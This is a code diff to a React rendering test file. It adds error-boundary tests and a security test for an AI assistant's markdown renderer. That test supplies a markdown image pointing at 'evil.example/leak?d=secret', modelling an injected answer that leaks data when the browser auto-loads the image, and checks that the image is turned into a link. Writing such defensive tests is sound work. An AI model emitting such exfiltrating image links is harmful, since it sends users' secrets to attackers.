@@ -24,6 +24,8 @@ import React from 'react';
 import { renderToString } from 'react-dom/server';
 import { AuthProvider } from '../src/context/AuthContext.jsx';
 import { CustomDialogProvider } from '../src/components/common/CustomDialogs.jsx';
+import AppErrorBoundary from '../src/components/common/AppErrorBoundary.jsx';
+import { AssistantMarkdown } from '../src/components/aiAssistant/AssistantMessageExtras.jsx';
 import AdminSectionAccessTab from '../src/components/leftsidebar/compofleftsidebar/adminqueue/AdminSectionAccessTab.jsx';
 import { MemoryRouter } from 'react-router-dom';
 import { AuthContext } from '../src/context/AuthContext.jsx';
@@ -71,8 +73,38 @@ const granted = { id: 1, name: 'G', email: 'g@x', position: 'employee', isActive
 const ungranted = { id: 2, name: 'U', email: 'u@x', position: 'employee', isActive: true, featureAccess: { rmw_data: false, buffer: false } };
 const legacy = { id: 3, name: 'L', email: 'l@x', position: 'employee', isActive: true };
 
+// Round 9 (BUG-F1-01): server rendering can't trigger an error boundary, so the
+// boundary's caught state is rendered directly - the screen a user sees instead
+// of a blank page.
+const boundaryAfter = (error, props = {}) => () => {
+  const b = new AppErrorBoundary(props);
+  b.state = AppErrorBoundary.getDerivedStateFromError(error);
+  return b.render();
+};
+
 const cases = [
   ['AuthProvider', () => h(AuthProvider, null, h('div', null, 'ok'))],
+
+  // Round 9 (SEC-F4-01): an injected answer must not make the browser load an image.
+  ['AssistantMarkdown: images become links, never auto-loaded', () => withDialogs(
+    h(AssistantMarkdown, { text: 'Here you go ![chart](https://evil.example/leak?d=secret) and [Open](https://rmw.example/x)' })
+  ), (html) => {
+    if (html.includes('<img')) throw new Error('an <img> tag was rendered');
+    if (!html.includes('[image: chart]')) throw new Error('image not turned into a link');
+  }],
+
+  ['AppErrorBoundary: healthy children render normally', () => h(AppErrorBoundary, null, h('div', null, 'children-ok')),
+    (html) => { if (!html.includes('children-ok')) throw new Error('children not rendered'); }],
+  ['AppErrorBoundary: a render crash shows a recovery panel, not a blank page', boundaryAfter(new TypeError("Cannot read properties of undefined (reading 'map')")),
+    (html) => {
+      if (!html.includes('Something went wrong') || !html.includes('Try again') || !html.includes('Reload page')) {
+        throw new Error('recovery panel missing');
+      }
+    }],
+  ['AppErrorBoundary: a stale chunk after a deploy offers a reload', boundaryAfter(new TypeError('Failed to fetch dynamically imported module: /assets/Dashboard-abc.js')),
+    (html) => {
+      if (!html.includes('new version') || html.includes('Try again')) throw new Error('chunk-error panel wrong');
+    }],
 
   ['AdminSectionAccessTab (populated)', () => withDialogs(
     h(AdminSectionAccessTab, { users, setUsers: () => {}, onViewInfo: () => {}, loading: false }, 'ok')
